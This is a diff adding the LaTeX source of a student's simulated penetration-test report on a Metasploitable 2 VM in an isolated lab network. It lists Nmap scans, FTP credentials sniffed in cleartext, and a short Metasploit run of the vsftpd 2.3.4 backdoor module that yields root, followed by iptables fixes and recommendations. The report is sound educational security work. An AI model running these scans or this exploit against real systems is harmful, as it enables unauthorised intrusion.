@@ -1,0 +1,471 @@
+\documentclass[12pt,a4paper]{report}
+
+% ── Packages ──────────────────────────────────────────────────────────────────
+\usepackage[a4paper, margin=2.5cm]{geometry}
+\usepackage[utf8]{inputenc}
+\usepackage[T1]{fontenc}
+\usepackage{lmodern}
+\usepackage{microtype}
+\usepackage{xcolor}
+\usepackage{graphicx}
+\usepackage{booktabs}
+\usepackage{longtable}
+\usepackage{array}
+\usepackage{colortbl}
+\usepackage{tabularx}
+\usepackage{multirow}
+\usepackage{hyperref}
+\usepackage{listings}
+\usepackage{fancyhdr}
+\usepackage{titlesec}
+\usepackage{enumitem}
+\usepackage{tcolorbox}
+\usepackage{parskip}
+\usepackage{float}
+\usepackage{caption}
+
+% ── Colors ────────────────────────────────────────────────────────────────────
+\definecolor{critical}{HTML}{C0392B}
+\definecolor{high}{HTML}{E67E22}
+\definecolor{medium}{HTML}{F1C40F}
+\definecolor{low}{HTML}{27AE60}
+\definecolor{info}{HTML}{2980B9}
+\definecolor{darkbg}{HTML}{1A1A2E}
+\definecolor{lightgray}{HTML}{F5F5F5}
+\definecolor{codebg}{HTML}{1E1E2E}
+\definecolor{codetext}{HTML}{CDD6F4}
+\definecolor{bordercolor}{HTML}{CCCCCC}
+
+% ── Hyperref ──────────────────────────────────────────────────────────────────
+\hypersetup{
+    colorlinks=true,
+    linkcolor=info,
+    urlcolor=info,
+    pdftitle={Security Audit Report - Metasploitable 2},
+    pdfauthor={Wiame},
+}
+
+% ── Page style ────────────────────────────────────────────────────────────────
+\pagestyle{fancy}
+\fancyhf{}
+\fancyhead[L]{\small\textcolor{gray}{Security Audit Report}}
+\fancyfoot[L]{\small\textcolor{gray}{Target: 192.168.200.102 (Metasploitable 2)}}
+\fancyfoot[R]{\small\textcolor{gray}{\thepage}}
+\renewcommand{\headrulewidth}{0.4pt}
+\renewcommand{\footrulewidth}{0.4pt}
+
+% ── Section formatting ────────────────────────────────────────────────────────
+\titleformat{\chapter}[display]
+  {\normalfont\huge\bfseries\color{darkbg}}{\chaptertitlename\ \thechapter}{20pt}{\Huge}
+\titleformat{\section}
+  {\normalfont\Large\bfseries\color{darkbg}}{\thesection}{1em}{}
+\titleformat{\subsection}
+  {\normalfont\large\bfseries\color{info}}{\thesubsection}{1em}{}
+
+% ── Terminal listing style ────────────────────────────────────────────────────
+\lstdefinestyle{terminal}{
+    backgroundcolor=\color{codebg},
+    basicstyle=\ttfamily\small\color{codetext},
+    breaklines=true,
+    keepspaces=true,
+    frame=single,
+    rulecolor=\color{gray!40},
+    xleftmargin=8pt,
+    xrightmargin=8pt,
+    aboveskip=8pt,
+    belowskip=8pt,
+}
+\lstset{style=terminal}
+
+% ── Severity badges ───────────────────────────────────────────────────────────
+\newcommand{\badgecritical}{\colorbox{critical}{\textcolor{white}{\small\bfseries CRITICAL}}}
+\newcommand{\badgehigh}{\colorbox{high}{\textcolor{white}{\small\bfseries HIGH}}}
+\newcommand{\badgemedium}{\colorbox{medium}{\textcolor{black}{\small\bfseries MEDIUM}}}
+\newcommand{\badgelow}{\colorbox{low}{\textcolor{white}{\small\bfseries LOW}}}
+\newcommand{\badgefixed}{\colorbox{low!80}{\textcolor{white}{\small\bfseries FIXED}}}
+\newcommand{\badgeopen}{\colorbox{critical!70}{\textcolor{white}{\small\bfseries OPEN}}}
+
+% ── tcolorbox ─────────────────────────────────────────────────────────────────
+\tcbuselibrary{skins,breakable}
+
+% ─────────────────────────────────────────────────────────────────────────────
+\begin{document}
+
+% ══════════════════════════════════════════════════════════════════════════════
+% COVER PAGE
+% ══════════════════════════════════════════════════════════════════════════════
+\begin{titlepage}
+\pagecolor{darkbg}\color{white}
+\vspace*{1.5cm}
+\begin{center}
+  {\small\textcolor{gray!60}{SIMULATED PENETRATION TEST}}\\[0.5cm]
+  \rule{\linewidth}{0.4pt}\\[1cm]
+  {\fontsize{34}{40}\selectfont\bfseries Security Audit Report}\\[0.4cm]
+  {\Large\textcolor{gray!80}{Virtual Network --- Metasploitable 2}}\\[2cm]
+
+  \begin{tabular}{r@{\hspace{8pt}}l}
+    \textcolor{gray!60}{Target}   & \texttt{192.168.200.102} --- Metasploitable 2 \\[4pt]
+    \textcolor{gray!60}{Attacker} & \texttt{192.168.200.101} --- Kali Linux \\[4pt]
+    \textcolor{gray!60}{Network}  & \texttt{192.168.200.0/24} (VirtualBox host-only) \\[4pt]
+    \textcolor{gray!60}{Date}     & May 10--11, 2026 \\[4pt]
+    \textcolor{gray!60}{Author}   & Wiame Boumalik \\[4pt]
+    \textcolor{gray!60}{Tools}    & Nmap 7.95, Wireshark, tcpdump, Metasploit \\[4pt]
+  \end{tabular}
+
+  \vspace{2cm}
+  \rule{\linewidth}{0.4pt}\\[1.2cm]
+
+  \begin{tabular}{cccc}
+    \fcolorbox{critical}{critical}{\parbox{2.6cm}{\centering\color{white}\bfseries\Large 4\\[2pt]\normalsize Critical}} &
+    \fcolorbox{high}{high}{\parbox{2.6cm}{\centering\color{white}\bfseries\Large 5\\[2pt]\normalsize High}} &
+    \fcolorbox{medium}{medium}{\parbox{2.6cm}{\centering\color{black}\bfseries\Large 4\\[2pt]\normalsize Medium}} &
+    \fcolorbox{low}{low}{\parbox{2.6cm}{\centering\color{white}\bfseries\Large 2\\[2pt]\normalsize Low}}
+  \end{tabular}\\[0.6cm]
+  {\large\textcolor{gray!70}{15 findings $\cdot$ 23 open ports $\cdot$ 6 audit phases completed}}
+\end{center}
+\end{titlepage}
+\nopagecolor\color{black}
+
+% ══════════════════════════════════════════════════════════════════════════════
+\tableofcontents\newpage
+
+% ══════════════════════════════════════════════════════════════════════════════
+\chapter{Executive Summary}
+% ══════════════════════════════════════════════════════════════════════════════
+
+A simulated black-box security audit was performed on \textbf{May 10--11, 2026} against \texttt{192.168.200.102} (Metasploitable 2) from Kali Linux at \texttt{192.168.200.101}, both running in an isolated VirtualBox host-only network. All six phases of a professional penetration test were completed: environment setup, network discovery, traffic capture, vulnerability analysis, reporting, and remediation with re-testing.
+
+\begin{tcolorbox}[colback=critical!8,colframe=critical,
+  title={\bfseries\color{white} Overall Risk: CRITICAL}]
+The target presents an extremely high attack surface. Multiple remote code execution vulnerabilities were confirmed exploitable, cleartext credentials were captured live in network traffic, and intentional backdoors were found. \textbf{This system must never be exposed to any production or internet-facing network.}
+\end{tcolorbox}
+
+\vspace{6pt}
+\begin{center}
+\begin{tabular}{clll}
+\toprule
+\textbf{Severity} & \textbf{Count} & \textbf{Representative Finding} & \textbf{CVSS} \\
+\midrule
+\rowcolor{critical!12} \badgecritical & 4 & vsftpd 2.3.4 backdoor (CVE-2011-2523) & 10.0 \\
+\rowcolor{high!8}      \badgehigh     & 5 & Telnet cleartext, Samba RCE (CVE-2007-2447) & 9.1--9.3 \\
+\rowcolor{medium!12}   \badgemedium   & 4 & MySQL unauthenticated, VNC weak auth & 5.3--6.5 \\
+\rowcolor{low!8}       \badgelow      & 2 & BIND version disclosure, rpcbind enum & 2.7--3.1 \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+% ══════════════════════════════════════════════════════════════════════════════
+\chapter{Methodology}
+% ══════════════════════════════════════════════════════════════════════════════
+
+\section{Scope and Environment}
+\begin{itemize}[leftmargin=*]
+  \item \textbf{Target}: \texttt{192.168.200.102} --- Metasploitable 2 (intentionally vulnerable Linux VM)
+  \item \textbf{Network}: Isolated VirtualBox host-only adapter \#2 (\texttt{192.168.200.0/24})
+  \item \textbf{Type}: Simulated black-box audit --- fully authorized lab environment
+\end{itemize}
+
+\section{Tools}
+\begin{center}
+\begin{tabular}{ll}
+\toprule
+\textbf{Tool} & \textbf{Purpose} \\
+\midrule
+Nmap 7.95   & Port scan, service/OS detection, NSE vulnerability scripts \\
+Wireshark   & Live packet capture and protocol analysis \\
+tcpdump     & CLI capture to \texttt{audit\_capture.pcap} \\
+Metasploit  & Exploitation demonstration (vsftpd backdoor) \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+\section{Audit Phases}
+\begin{enumerate}[leftmargin=*]
+  \item \textbf{Environment setup} --- VirtualBox, Kali, Metasploitable, host-only network
+  \item \textbf{Network discovery} --- Ping sweep, full port scan, service fingerprinting, NSE scripts
+  \item \textbf{Traffic capture} --- Wireshark filters, cleartext credential extraction
+  \item \textbf{Vulnerability analysis} --- CVE matching, CVSS scoring, risk classification
+  \item \textbf{Reporting} --- Structured findings with evidence and recommendations
+  \item \textbf{Remediation \& re-test} --- Service shutdown, iptables rules, Nmap re-verification
+\end{enumerate}
+
+% ══════════════════════════════════════════════════════════════════════════════
+\chapter{Phase 2 --- Network Discovery (Nmap)}
+% ══════════════════════════════════════════════════════════════════════════════
+
+\section{Commands Executed}
+\begin{lstlisting}
+nmap -sn 192.168.200.0/24
+nmap -p- -T4 192.168.200.102 -oN phase2_ports.txt
+nmap -sV -O -A 192.168.200.102 -oN phase2_services.txt
+nmap --script vuln 192.168.200.102 -oN phase2_vulns.txt
+\end{lstlisting}
+
+\section{Discovered Open Ports}
+\begin{center}
+\begin{longtable}{lll}
+\toprule
+\textbf{Port} & \textbf{Service} & \textbf{Version} \\
+\midrule\endhead
+21/tcp   & FTP        & vsftpd 2.3.4 \\
+22/tcp   & SSH        & OpenSSH 4.7p1 Debian 8ubuntu1 \\
+23/tcp   & Telnet     & Linux telnetd \\
+25/tcp   & SMTP       & Postfix smtpd \\
+53/tcp   & DNS        & ISC BIND 9.4.2 \\
+80/tcp   & HTTP       & Apache httpd 2.2.8 (Ubuntu) DAV/2 \\
+111/tcp  & rpcbind    & v2 (RPC \#100000) \\
+139/tcp  & NetBIOS    & Samba smbd 3.X--4.X \\
+445/tcp  & SMB        & Samba smbd 3.0.20-Debian \\
+512/tcp  & rexec      & netkit-rsh rexecd \\
+513/tcp  & rlogin     & OpenBSD/Solaris rlogind \\
+514/tcp  & rsh        & Netkit rshd \\
+1099/tcp & Java RMI   & GNU Classpath grmiregistry \\
+1524/tcp & Bindshell  & Metasploitable root shell \\
+2049/tcp & NFS        & 2--4 (RPC \#100003) \\
+2121/tcp & FTP        & ProFTPD 1.3.1 \\
+3306/tcp & MySQL      & 5.0.51a-3ubuntu5 \\
+5432/tcp & PostgreSQL & 8.3.0--8.3.7 \\
+5900/tcp & VNC        & Protocol 3.3 \\
+6000/tcp & X11        & (access denied) \\
+6667/tcp & IRC        & UnrealIRCd (trojaned) \\
+8009/tcp & AJP13      & Apache Jserv Protocol v1.3 \\
+8180/tcp & HTTP       & Apache Tomcat/Coyote JSP 1.1 \\
+\bottomrule
+\caption{23 open TCP ports discovered on 192.168.200.102}
+\end{longtable}
+\end{center}
+
+% ══════════════════════════════════════════════════════════════════════════════
+\chapter{Phase 3 --- Traffic Capture (Wireshark)}
+% ══════════════════════════════════════════════════════════════════════════════
+
+\section{Capture Command}
+\begin{lstlisting}
+sudo tcpdump -i eth0 -w audit_capture.pcap
+\end{lstlisting}
+
+\section{Filter 1 --- All Target Traffic}
+
+Filter: \texttt{ip.addr == 192.168.200.102}
+
+\begin{figure}[H]
+  \centering
+  \includegraphics[width=\linewidth]{filter1.png}
+  \caption{Wireshark --- Filter 1: all packets to/from 192.168.200.102}
+\end{figure}
+
+\section{Filter 2 --- Cleartext Protocols}
+
+Filter: \texttt{ftp || telnet || http}
+
+\begin{figure}[H]
+  \centering
+  \includegraphics[width=\linewidth]{filter2.png}
+  \caption{Wireshark --- Filter 2: FTP, Telnet, and HTTP traffic isolated}
+\end{figure}
+
+\section{Critical Finding: FTP Cleartext Credentials}
+
+Using \textbf{Follow TCP Stream} on an FTP packet, the credentials were captured in plain text:
+
+\begin{lstlisting}
+220 (vsFTPd 2.3.4)
+USER msfadmin
+331 Please specify the password.
+PASS msfadmin
+230 Login successful.
+\end{lstlisting}
+
+\begin{figure}[H]
+  \centering
+  \includegraphics[width=\linewidth]{ftpcleartext.png}
+  \caption{Wireshark --- FTP cleartext credentials captured via Follow TCP Stream}
+\end{figure}
+
+\begin{tcolorbox}[colback=critical!8,colframe=critical,
+  title={\bfseries\color{white} Finding: Cleartext Credential Transmission}]
+FTP transmits all data including usernames and passwords without encryption. Credentials \texttt{msfadmin:msfadmin} were confirmed captured passively during this audit session.
+\end{tcolorbox}
+
+% ══════════════════════════════════════════════════════════════════════════════
+\chapter{Phase 4 --- Vulnerability Analysis}
+% ══════════════════════════════════════════════════════════════════════════════
+
+\section{Complete Findings Table}
+\begin{center}
+\begin{longtable}{p{1.6cm}p{2.6cm}p{2.8cm}p{1.3cm}p{1.6cm}p{1.5cm}}
+\toprule
+\textbf{Port} & \textbf{Service} & \textbf{CVE} & \textbf{CVSS} & \textbf{Risk} & \textbf{Status} \\
+\midrule\endhead
+\rowcolor{critical!12}
+21/tcp   & vsftpd 2.3.4     & CVE-2011-2523        & 10.0 & \badgecritical & \badgefixed \\
+\rowcolor{critical!12}
+1524/tcp & Root bindshell   & Intentional backdoor & 10.0 & \badgecritical & \badgeopen  \\
+\rowcolor{critical!12}
+6667/tcp & UnrealIRCd       & CVE-2010-2075        & 9.8  & \badgecritical & \badgeopen  \\
+\rowcolor{critical!12}
+1099/tcp & Java RMI         & RMI classloader RCE  & 9.3  & \badgecritical & \badgeopen  \\
+\rowcolor{high!8}
+23/tcp   & Telnet           & Cleartext protocol   & 9.1  & \badgehigh     & \badgefixed \\
+\rowcolor{high!8}
+512--514 & rexec/rlogin/rsh & Legacy cleartext     & 9.1  & \badgehigh     & \badgeopen  \\
+\rowcolor{high!8}
+445/tcp  & Samba 3.0.20     & CVE-2007-2447        & 9.3  & \badgehigh     & \badgeopen  \\
+\rowcolor{high!8}
+5432/tcp & PostgreSQL       & CVE-2014-0224        & 7.4  & \badgehigh     & \badgeopen  \\
+\rowcolor{high!8}
+80/tcp   & Apache 2.2.8     & CVE-2007-6750 + SQLi & 7.8  & \badgehigh     & \badgeopen  \\
+\rowcolor{medium!10}
+3306/tcp & MySQL 5.0        & No auth from network & 6.5  & \badgemedium   & \badgeopen  \\
+\rowcolor{medium!10}
+25/tcp   & Postfix SMTP     & CVE-2015-4000        & 5.9  & \badgemedium   & \badgeopen  \\
+\rowcolor{medium!10}
+2049/tcp & NFS              & World-readable share & 6.0  & \badgemedium   & \badgeopen  \\
+\rowcolor{medium!10}
+5900/tcp & VNC              & Weak auth (v3.3)     & 5.3  & \badgemedium   & \badgeopen  \\
+\rowcolor{low!8}
+53/tcp   & ISC BIND 9.4.2   & Version disclosure   & 3.1  & \badgelow      & \badgeopen  \\
+\rowcolor{low!8}
+111/tcp  & rpcbind v2       & Service enumeration  & 2.7  & \badgelow      & \badgeopen  \\
+\bottomrule
+\caption{Full vulnerability matrix with CVSS scores and remediation status}
+\end{longtable}
+\end{center}
+
+\section{Exploitation Demonstration --- vsftpd 2.3.4 (Metasploit)}
+
+\begin{figure}[H]
+  \centering
+  \includegraphics[width=\linewidth]{metasploitable.png}
+  \caption{Metasploit --- exploit/unix/ftp/vsftpd\_234\_backdoor gaining root shell on 192.168.200.102}
+\end{figure}
+
+\begin{lstlisting}
+msfconsole
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS 192.168.200.102
+run
+# Result: uid=0(root) gid=0(root)
+\end{lstlisting}
+
+\begin{tcolorbox}[colback=critical!8,colframe=critical,
+  title={\bfseries\color{white} Confirmed: Unauthenticated Root Access via vsftpd}]
+The exploit completed successfully, returning \texttt{uid=0(root)}. Full system compromise is achievable by any unauthenticated attacker with network access to port 21.
+\end{tcolorbox}
+
+% ══════════════════════════════════════════════════════════════════════════════
+\chapter{Phase 6 --- Remediation \& Re-test}
+% ══════════════════════════════════════════════════════════════════════════════
+
+\section{Remediation Commands Applied}
+
+\begin{lstlisting}
+ssh -o HostKeyAlgorithms=+ssh-rsa \
+    -o KexAlgorithms=+diffie-hellman-group1-sha1 \
+    msfadmin@192.168.200.102
+
+sudo kill 4553
+sudo iptables -A INPUT -p tcp --dport 21 -j DROP
+sudo iptables -A INPUT -p tcp --dport 23 -j DROP
+sudo iptables -L | grep -E '21|23'
+\end{lstlisting}
+
+
+\section{Re-test Results}
+
+\begin{lstlisting}
+nmap -sV -p 21,23,445 192.168.200.102 -oN phase6_retest.txt
+\end{lstlisting}
+
+\begin{center}
+\begin{tabular}{lccc}
+\toprule
+\textbf{Port / Service} & \textbf{Before} & \textbf{After} & \textbf{Result} \\
+\midrule
+21/tcp --- FTP (ProFTPD) & \textcolor{critical}{Open} & \textcolor{low}{Filtered} & \badgefixed \\
+23/tcp --- Telnet        & \textcolor{critical}{Open} & \textcolor{low}{Filtered} & \badgefixed \\
+445/tcp --- Samba 3.0.20 & \textcolor{critical}{Open} & \textcolor{critical}{Open} & \badgeopen  \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+% ══════════════════════════════════════════════════════════════════════════════
+\chapter{Recommendations}
+% ══════════════════════════════════════════════════════════════════════════════
+
+\section{Critical \& High Priority}
+\begin{enumerate}[leftmargin=*, label=\textbf{\arabic*.}]
+  \item Disable all cleartext protocols: FTP, Telnet, rsh/rlogin/rexec. Replace with SSH/SFTP.
+  \item Close the root bindshell on port 1524 and remove the backdoor binary.
+  \item Remove trojaned UnrealIRCd and verify package integrity.
+  \item Update Samba from 3.0.20 to a patched release (CVE-2007-2447).
+  \item Disable Java RMI registry or restrict remote classloading.
+\end{enumerate}
+
+\section{Medium Priority}
+\begin{enumerate}[leftmargin=*, label=\textbf{\arabic*.}]
+  \item Bind MySQL to localhost. Enforce strong root password. Remove anonymous accounts.
+  \item Disable SSLv2/SSLv3. Enforce TLS 1.2 minimum across all services.
+  \item Restrict NFS exports with strict IP allowlisting.
+  \item Upgrade VNC to protocol 3.8+ and tunnel over SSH.
+\end{enumerate}
+
+\section{Low Priority}
+\begin{enumerate}[leftmargin=*, label=\textbf{\arabic*.}]
+  \item Hide BIND version string and update to a supported release.
+  \item Restrict rpcbind or disable if NFS/NIS is unused.
+\end{enumerate}
+
+% ══════════════════════════════════════════════════════════════════════════════
+\chapter{Conclusion}
+% ══════════════════════════════════════════════════════════════════════════════
+
+This simulated audit demonstrated a complete professional penetration testing workflow. The target \texttt{192.168.200.102} presented \textbf{15 confirmed vulnerabilities} including 4 Critical findings with CVSS scores of 9.3--10.0.
+
+\begin{itemize}[leftmargin=*]
+  \item \textbf{Phase 2}: 23 open ports identified; service versions and OS fingerprinted with Nmap
+  \item \textbf{Phase 3}: FTP and Telnet cleartext credentials captured live with Wireshark
+  \item \textbf{Phase 4}: 15 CVEs rated with CVSS v3; vsftpd backdoor exploited via Metasploit confirming root access
+  \item \textbf{Phase 6}: FTP and Telnet remediated via iptables DROP rules; re-test confirmed ports filtered
+\end{itemize}
+
+The project demonstrates the critical importance of disabling legacy protocols, patching software, conducting regular audits, and verifying remediations with re-testing.
+
+% ══════════════════════════════════════════════════════════════════════════════
+\appendix
+\chapter{Appendix A --- Nmap Key Output}
+% ══════════════════════════════════════════════════════════════════════════════
+
+\begin{lstlisting}
+# phase2_services.txt (excerpt)
+21/tcp   open  ftp         vsftpd 2.3.4
+23/tcp   open  telnet      Linux telnetd
+80/tcp   open  http        Apache httpd 2.2.8 ((Ubuntu) DAV/2)
+445/tcp  open  netbios-ssn Samba smbd 3.0.20-Debian
+1524/tcp open  bindshell   Metasploitable root shell
+6667/tcp open  irc         UnrealIRCd
+OS details: Linux 2.6.9 - 2.6.33
+
+# phase2_vulns.txt (key findings)
+21/tcp  ftp-vsftpd-backdoor: VULNERABLE (Exploitable)
+        CVE-2011-2523  =>  uid=0(root) gid=0(root)
+1099/tcp rmi-vuln-classloader: VULNERABLE (RCE)
+6667/tcp irc-unrealircd-backdoor: Trojaned version detected
+
+# phase6_retest.txt
+21/tcp  filtered  ftp
+23/tcp  filtered  telnet
+445/tcp open      netbios-ssn  Samba smbd 3.0.20-Debian
+\end{lstlisting}
+
+\chapter{Appendix B --- Captured Files}
+
+\begin{itemize}[leftmargin=*]
+  \item \texttt{audit\_capture.pcap} --- Wireshark packet capture
+  \item \texttt{phase2\_ports.txt} --- Full 65535-port scan output
+  \item \texttt{phase2\_services.txt} --- Service/OS fingerprinting output
+  \item \texttt{phase2\_vulns.txt} --- NSE vulnerability script output
+  \item \texttt{phase6\_retest.txt} --- Post-remediation re-test output
+\end{itemize}
+
+\end{document}
